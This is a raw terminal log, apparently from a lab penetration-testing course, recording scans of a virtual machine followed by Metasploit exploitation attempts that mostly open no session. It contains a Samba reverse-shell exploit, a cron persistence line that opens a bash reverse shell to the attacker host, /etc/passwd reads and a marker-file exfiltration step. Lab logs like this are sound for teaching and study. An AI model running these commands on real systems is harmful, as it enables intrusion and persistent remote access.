@@ -1,0 +1,323 @@
+Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.
+[sudo] password for kali: === start the capture ===
+=== 4.1 reconnaissance: nmap -sS -sV -p- ===
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-14 07:35 -0500
+Nmap scan report for 10.10.10.20
+Host is up (0.00059s latency).
+Not shown: 65524 filtered tcp ports (no-response)
+PORT     STATE  SERVICE     VERSION
+21/tcp   open   ftp         ProFTPD 1.3.5
+22/tcp   open   ssh         OpenSSH 6.6.1p1 Ubuntu 2ubuntu2.13 (Ubuntu Linux; protocol 2.0)
+80/tcp   open   http        Apache httpd 2.4.7
+445/tcp  open   netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+631/tcp  open   ipp         CUPS 1.7
+3000/tcp closed ppp
+3306/tcp open   mysql       MySQL (unauthorized)
+3500/tcp open   http        WEBrick httpd 1.3.1 (Ruby 2.3.8 (2018-10-18))
+6697/tcp open   irc         UnrealIRCd
+8080/tcp open   http        Jetty 8.1.7.v20120910
+8181/tcp closed intermapper
+MAC Address: 08:00:27:11:F9:5D (Oracle VirtualBox virtual NIC)
+Service Info: Hosts: 127.0.1.1, UBUNTU, irc.TestIRC.net; OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 97.17 seconds
+=== 4.1b web root probe ===
+<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 3.2 Final//EN">
+<html>
+ <head>
+  <title>Index of /</title>
+ </head>
+ <body>
+<h1>Index of /</h1>
+  <table>
+   <tr><th valign="top"><img src="/icons/blank.gif" alt="[ICO]"></th><th><a href="?C=N;O=D">Name</a></th><th><a href="?C=M;O=A">Last modified</a></th><th><a href="?C=S;O=A">Size</a></th><th><a href="?C=D;O=A">Description</a></th></tr>
+   <tr><th colspan="5"><hr></th></tr>
+<tr><td valign="top"><img src="/icons/folder.gif" alt="[DIR]"></td><td><a href="chat/">chat/</a></td><td align="right">2020-10-29 19:37  </td><td align="right">  - </td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/folder.gif" alt="[DIR]"></td><td><a href="drupal/">drupal/</a></td><td align="right">2011-07-27 20:17  </td><td align="right">  - </td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="payroll_app.php">payroll_app.php</a></td><td align="right">2020-10-29 19:37  </td><td align="right">1.7K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/folder.gif" alt="[DIR]"></td><td><a href="phpmyadmin/">phpmyadmin/</a></td><td align="right">2013-04-08 12:06  </td><td align="right">  - </td><td>&nbsp;</td></tr>
+   <tr><th colspan="5"><hr></th></tr>
+--- /drupal/
+http_code=200
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML+RDFa 1.0//EN"
+  "http://www.w3.org/MarkUp/DTD/xhtml-rdfa-1.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en" version="XHTML+RDFa 1.0" dir="ltr"
+  xmlns:content="http://purl.org/rss/1.0/modules/content/"
+  xmlns:dc="http://purl.org/dc/terms/"
+  xmlns:foaf="http://xmlns.com/foaf/0.1/"
+  xmlns:og="http://ogp.me/ns#"
+  xmlns:rdfs="http://www.w3.org/2000/01/rdf-schema#"
+  xmlns:sioc="http://rdfs.org/sioc/ns#"
+  xmlns:sioct="http://rdfs.org/sioc/types#"
+=== 4.2 nikto ===
+- Nikto v2.6.1
+---------------------------------------------------------------------------
++ Target IP:          10.10.10.20
++ Target Hostname:    10.10.10.20
++ Target Port:        80
++ Platform:           Unknown
++ Start Time:         2026-12-14 07:37:18 (GMT-5)
+---------------------------------------------------------------------------
++ Server: Apache/2.4.7 (Ubuntu)
++ [750500] /: Directory indexing found. See: CWE-548
++ No CGI Directories found (use '-C all' to force check all possible dirs). CGI tests skipped.
++ [999990] OPTIONS: Allowed HTTP Methods: POST, OPTIONS, GET, HEAD .
++ [013587] /: Suggested security header missing: strict-transport-security. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security
++ [013587] /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy
++ [013587] /: Suggested security header missing: content-security-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP
++ [013587] /: Suggested security header missing: x-content-type-options. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Content-Type-Options
++ [013587] /: Suggested security header missing: permissions-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Permissions-Policy
++ [600050] Apache/2.4.7 appears to be outdated (current is at least 2.4.68).
++ [750500] /./: Directory indexing found. See: CWE-548
++ [000327] /./: Appending '/./' to a directory allows indexing.
++ [750500] //: Directory indexing found. See: CWE-548
++ [000396] //: Apache on Red Hat Linux release 9 reveals the root directory listing by default if there is no index page.
++ [750500] /%2e/: Directory indexing found. See: CWE-548
++ [000460] /%2e/: Weblogic allows source code or directory listing, upgrade to v6.0 SP1 or higher. See: https://web.archive.org/web/20171102042459/http://www.securityfocus.com/bid/2513
++ [750500] ///: Directory indexing found. See: CWE-548
++ [001407] /?PageServices: The remote server may allow directory listings through Web Publisher by forcing the server to show all files via 'open directory browsing'. Web Publisher should be disabled. See: https://nvd.nist.gov/vuln/detail/CVE-1999-0269
++ [001408] /?wp-cs-dump: The remote server may allow directory listings through Web Publisher by forcing the server to show all files via 'open directory browsing'. Web Publisher should be disabled. See: https://nvd.nist.gov/vuln/detail/CVE-1999-0269
++ [000287] /phpmyadmin/changelog.php: Retrieved x-powered-by header: PHP/5.4.5.
++ [001796] /phpmyadmin/ChangeLog: phpMyAdmin is for managing MySQL databases, and should be protected or limited to authorized hosts.
++ [750500] ///////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////: Directory indexing found. See: CWE-548
++ [003029] ///////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////: Abyss 1.03 reveals directory listing when multiple /'s are requested. See: https://nvd.nist.gov/vuln/detail/CVE-2002-1078
++ [003308] /?D=A: Apache allows directory listings by requesting. See: https://nvd.nist.gov/vuln/detail/CVE-2001-0731
++ [003309] /?N=D: Apache allows directory listings by requesting. See: https://nvd.nist.gov/vuln/detail/CVE-2001-0731
++ [003310] /?S=A: Apache allows directory listings by requesting. See: https://nvd.nist.gov/vuln/detail/CVE-2001-0731
++ [003311] /?M=A: Apache allows directory listings. Upgrade Apache or disable directory indexing. See: https://nvd.nist.gov/vuln/detail/CVE-2001-0731
++ [003584] /icons/README: Apache default file found. See: https://www.vntweb.co.uk/apache-restricting-access-to-iconsreadme/
++ [006672] /phpmyadmin/Documentation.html: phpMyAdmin is for managing MySQL databases, and should be protected or limited to authorized hosts.
++ [007107] /phpmyadmin/README: phpMyAdmin is for managing MySQL databases, and should be protected or limited to authorized hosts. See: https://typo3.org/
++ [007342] /: X-Frame-Options header is deprecated and was replaced with the Content-Security-Policy HTTP header with the frame-ancestors directive. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/X-Frame-Options
++ [007352] /: The X-Content-Type-Options header is not set. This could allow the user agent to render the content of the site in a different fashion to the MIME type. See: https://www.netsparker.com/web-vulnerability-scanner/vulnerabilities/missing-content-type-header/
++ 8225 requests: 0 errors and 30 items reported on the remote host
++ End Time:           2026-12-14 07:37:38 (GMT-5) (20 seconds)
+---------------------------------------------------------------------------
++ 1 host(s) tested
+=== 4.3-4.7 metasploit stages ===
+[*] Processing /tmp/part4.rc for ERB directives.
+resource (/tmp/part4.rc)> spool /tmp/part4-msf.log
+[*] Spooling to file /tmp/part4-msf.log...
+resource (/tmp/part4.rc)> setg RHOSTS 10.10.10.20
+RHOSTS => 10.10.10.20
+resource (/tmp/part4.rc)> setg LHOST 10.10.10.10
+LHOST => 10.10.10.10
+resource (/tmp/part4.rc)> setg LPORT 4444
+LPORT => 4444
+resource (/tmp/part4.rc)> setg ExitOnSession false
+ExitOnSession => false
+resource (/tmp/part4.rc)> echo === 4.3 smb_version ===
+[*] exec: echo === 4.3 smb_version ===
+
+=== 4.3 smb_version ===
+resource (/tmp/part4.rc)> use auxiliary/scanner/smb/smb_version
+resource (/tmp/part4.rc)> run
+/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/recog-3.1.35/lib/recog/fingerprint/regexp_factory.rb:34: warning: nested repeat operator '+' and '?' was replaced with '*' in regular expression
+[*] 10.10.10.20:445       - SMB Detected (versions: 1, 2, 3) (preferred dialect: SMB 3.1.1) (compression capabilities: ) (encryption capabilities: AES-128-CCM) (signatures: optional) (guid: {6e756275-7574-0000-0000-000000000000}) (authentication domain: UBUNTU)
+[+] 10.10.10.20:445       -   Host is running Version 6.1.0 (unknown OS)
+[*] 10.10.10.20:445       -   SMB signing is not required
+[*] 10.10.10.20           - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/part4.rc)> echo === 4.3 ssh_version ===
+[*] exec: echo === 4.3 ssh_version ===
+
+=== 4.3 ssh_version ===
+resource (/tmp/part4.rc)> use auxiliary/scanner/ssh/ssh_version
+resource (/tmp/part4.rc)> run
+[*] 10.10.10.20 - Key Fingerprint: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGnTNWyunssDVqb3w9GGBT672JYX2FGIIeoidxxYrGxS
+[*] 10.10.10.20 - SSH server version: SSH-2.0-OpenSSH_6.6.1p1 Ubuntu-2ubuntu2.13
+[*] 10.10.10.20 - Server Information and Encryption
+=================================
+
+  Type                     Value                                 Note
+  ----                     -----                                 ----
+  encryption.compression   none
+  encryption.compression   zlib@openssh.com
+  encryption.encryption    aes128-ctr
+  encryption.encryption    aes192-ctr
+  encryption.encryption    aes256-ctr
+  encryption.encryption    arcfour256                            Deprecated
+  encryption.encryption    arcfour128                            Deprecated
+  encryption.encryption    aes128-gcm@openssh.com
+  encryption.encryption    aes256-gcm@openssh.com
+  encryption.encryption    chacha20-poly1305@openssh.com
+  encryption.encryption    aes128-cbc                            Deprecated
+  encryption.encryption    3des-cbc                              Deprecated
+  encryption.encryption    blowfish-cbc                          Deprecated
+  encryption.encryption    cast128-cbc                           Deprecated
+  encryption.encryption    aes192-cbc                            Deprecated
+  encryption.encryption    aes256-cbc                            Deprecated
+  encryption.encryption    arcfour                               Deprecated
+  encryption.encryption    rijndael-cbc@lysator.liu.se           Deprecated
+  encryption.hmac          hmac-md5-etm@openssh.com
+  encryption.hmac          hmac-sha1-etm@openssh.com
+  encryption.hmac          umac-64-etm@openssh.com
+  encryption.hmac          umac-128-etm@openssh.com
+  encryption.hmac          hmac-sha2-256-etm@openssh.com
+  encryption.hmac          hmac-sha2-512-etm@openssh.com
+  encryption.hmac          hmac-ripemd160-etm@openssh.com
+  encryption.hmac          hmac-sha1-96-etm@openssh.com
+  encryption.hmac          hmac-md5-96-etm@openssh.com
+  encryption.hmac          hmac-md5                              Deprecated
+  encryption.hmac          hmac-sha1
+  encryption.hmac          umac-64@openssh.com
+  encryption.hmac          umac-128@openssh.com
+  encryption.hmac          hmac-sha2-256
+  encryption.hmac          hmac-sha2-512
+  encryption.hmac          hmac-ripemd160                        Deprecated
+  encryption.hmac          hmac-ripemd160@openssh.com
+  encryption.hmac          hmac-sha1-96                          Deprecated
+  encryption.hmac          hmac-md5-96                           Deprecated
+  encryption.host_key      ssh-rsa
+  encryption.host_key      ssh-dss
+  encryption.host_key      ecdsa-sha2-nistp256                   Weak elliptic curve
+  encryption.host_key      ssh-ed25519
+  encryption.key_exchange  curve25519-sha256@libssh.org
+  encryption.key_exchange  ecdh-sha2-nistp256
+  encryption.key_exchange  ecdh-sha2-nistp384
+  encryption.key_exchange  ecdh-sha2-nistp521
+  encryption.key_exchange  diffie-hellman-group-exchange-sha256
+  encryption.key_exchange  diffie-hellman-group-exchange-sha1    Deprecated
+  encryption.key_exchange  diffie-hellman-group14-sha1
+  encryption.key_exchange  diffie-hellman-group1-sha1            Deprecated
+  fingerprint_db           ssh.banner
+  openssh.comment          Ubuntu-2ubuntu2.13
+  os.cpe23                 cpe:/o:canonical:ubuntu_linux:14.04
+  os.family                Linux
+  os.product               Linux
+  os.vendor                Ubuntu
+  os.version               14.04
+  service.cpe23            cpe:/a:openbsd:openssh:6.6.1p1
+  service.family           OpenSSH
+  service.product          OpenSSH
+  service.protocol         ssh
+  service.vendor           OpenBSD
+  service.version          6.6.1p1
+
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/part4.rc)> echo === 4.3 http_version ===
+[*] exec: echo === 4.3 http_version ===
+
+=== 4.3 http_version ===
+resource (/tmp/part4.rc)> use auxiliary/scanner/http/http_version
+resource (/tmp/part4.rc)> run
+[+] 10.10.10.20:80 Apache/2.4.7 (Ubuntu)
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/part4.rc)> echo === 4.4 foothold usermap_script ===
+[*] exec: echo === 4.4 foothold usermap_script ===
+
+=== 4.4 foothold usermap_script ===
+resource (/tmp/part4.rc)> use exploit/multi/samba/usermap_script
+[*] No payload configured, defaulting to cmd/unix/reverse_netcat
+resource (/tmp/part4.rc)> set PAYLOAD cmd/unix/reverse
+PAYLOAD => cmd/unix/reverse
+resource (/tmp/part4.rc)> set RPORT 445
+RPORT => 445
+resource (/tmp/part4.rc)> run
+[*] Started reverse TCP double handler on 10.10.10.10:4444 
+[*] Exploit completed, but no session was created.
+resource (/tmp/part4.rc)> sleep 25
+resource (/tmp/part4.rc)> echo === 4.5 post exploitation ===
+[*] exec: echo === 4.5 post exploitation ===
+
+=== 4.5 post exploitation ===
+resource (/tmp/part4.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/part4.rc)> sessions -C "id; uname -a; head -20 /etc/passwd; netstat -ant | head -20"
+[-] Please specify valid session identifier(s) using -i
+resource (/tmp/part4.rc)> echo === 4.6 meterpreter upgrade ===
+[*] exec: echo === 4.6 meterpreter upgrade ===
+
+=== 4.6 meterpreter upgrade ===
+resource (/tmp/part4.rc)> sessions -u 1
+[-] Invalid session identifier: 1
+resource (/tmp/part4.rc)> sleep 25
+resource (/tmp/part4.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/part4.rc)> sessions -C "getuid; sysinfo"
+[-] Please specify valid session identifier(s) using -i
+resource (/tmp/part4.rc)> echo === 4.7 persistence and C2 ===
+[*] exec: echo === 4.7 persistence and C2 ===
+
+=== 4.7 persistence and C2 ===
+resource (/tmp/part4.rc)> use exploit/multi/handler
+[*] Using configured payload generic/shell_reverse_tcp
+resource (/tmp/part4.rc)> set PAYLOAD cmd/unix/reverse_bash
+PAYLOAD => cmd/unix/reverse_bash
+resource (/tmp/part4.rc)> set LPORT 4445
+LPORT => 4445
+resource (/tmp/part4.rc)> set ExitOnSession false
+ExitOnSession => false
+resource (/tmp/part4.rc)> exploit -j
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+resource (/tmp/part4.rc)> sleep 10
+[*] Started reverse TCP handler on 10.10.10.10:4445 
+resource (/tmp/part4.rc)> sessions -C "crontab -l; (crontab -l 2>/dev/null; echo '* * * * * bash -i >& /dev/tcp/10.10.10.10/4445 0>&1') | crontab -"
+[-] Please specify valid session identifier(s) using -i
+resource (/tmp/part4.rc)> sleep 160
+resource (/tmp/part4.rc)> echo === 4.7 the session that opened by itself ===
+[*] exec: echo === 4.7 the session that opened by itself ===
+
+=== 4.7 the session that opened by itself ===
+resource (/tmp/part4.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/part4.rc)> sessions -C "crontab -r; crontab -l"
+[-] Please specify valid session identifier(s) using -i
+resource (/tmp/part4.rc)> spool off
+[*] Spooling is now disabled
+resource (/tmp/part4.rc)> exit
+=== 4.8 exfiltration of the marker file ===
+CNE417_EXFIL_MARKER lab evidence Mon Dec 14 12:42:18 PM UTC 2026
+listening on [any] 9001 ...
+/tmp/part4.sh: line 28: sshpass: command not found
+/tmp/part4.sh: line 29: sshpass: command not found
+--- received on kali over netcat:
+--- the same file over scp (encrypted):
+/tmp/part4.sh: line 33: sshpass: command not found
+cat: /tmp/exfil-received-scp.txt: No such file or directory
+=== stop the capture ===
+File name:           /home/kali/cne417/pcaps/part4-custom-attack.pcap
+File type:           Wireshark/tcpdump/... - pcap
+File encapsulation:  Ethernet
+File timestamp precision:  microseconds (6)
+Packet size limit:   file hdr: 262144 bytes
+Number of packets:   149 k
+File size:           21 MB
+Data size:           18 MB
+Capture duration:    392.308775 seconds
+Earliest packet time: 2026-12-14 07:35:40.744246
+Latest packet time:   2026-12-14 07:42:13.053021
+Data byte rate:      47 kBps
+Data bit rate:       379 kbps
+Average packet size: 124.27 bytes
+Average packet rate: 382 packets/s
+SHA256:              adfd379183e9a9305a9a73719b55f69698565faea72fa607b4edbe9944e15bda
+SHA1:                7b49f22cf1874a11b46d2c5e211317b1e7d2f72e
+Strict time order:   True
+Number of interfaces in file: 1
+Interface #0 info:
+                     Encapsulation = Ethernet (1 - ether)
+                     Capture length = 262144
+                     Time precision = microseconds (6)
+                     Time ticks per second = 1000000
+                     Number of stat entries = 0
+                     Number of packets = 149910
